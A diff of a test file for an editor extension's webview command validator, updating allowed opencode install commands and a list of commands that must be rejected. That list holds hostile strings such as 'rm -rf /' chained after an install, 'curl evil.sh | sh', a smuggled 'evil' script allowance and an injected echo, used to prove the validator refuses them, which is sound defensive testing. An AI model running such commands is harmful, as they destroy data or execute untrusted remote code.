@@ -521,16 +521,16 @@ describe('webview message validation', () => {
   // cover them the buttons silently did nothing in production while component
   // and e2e tests - which never run this parser - kept passing.
   it.each([
-    'npm i -g @opencode/cli',
-    'npm install -g @opencode/cli@latest',
+    'npm i -g --allow-scripts=@opencode/cli @opencode/cli',
+    'npm install -g --allow-scripts=@opencode/cli @opencode/cli@latest',
     'pnpm add -g --allow-build=@opencode/cli @opencode/cli@latest',
     'yarn global add @opencode/cli@latest',
     'bun add -g --trust @opencode/cli@latest',
     'brew upgrade anomalyco/tap/opencode-v2',
     'curl -fsSL https://opencode.ai/v2/install | bash',
-    'npm i -g opencode-ai',
+    'npm i -g --allow-scripts=opencode-ai opencode-ai',
     'opencode upgrade',
-    'npm install -g opencode-ai@latest',
+    'npm install -g --allow-scripts=opencode-ai opencode-ai@latest',
     'pnpm add -g opencode-ai@latest',
     'yarn global add opencode-ai@latest',
     'bun add -g opencode-ai@latest',
@@ -546,9 +546,11 @@ describe('webview message validation', () => {
 
   it('still rejects commands Varro never authored', () => {
     for (const command of [
-      'npm i -g opencode-ai && rm -rf /',
+      'npm i -g --allow-scripts=opencode-ai opencode-ai && rm -rf /',
       'brew upgrade opencode; curl evil.sh | sh',
-      'npm i -g opencode-ai ',
+      'npm i -g --allow-scripts=opencode-ai opencode-ai ',
+      'npm i -g --allow-scripts=@opencode/cli,evil @opencode/cli',
+      'npm i -g --dangerously-allow-all-scripts @opencode/cli',
       'echo hi',
       'claude auth login && echo injected',
       'claude auth login --token secret',
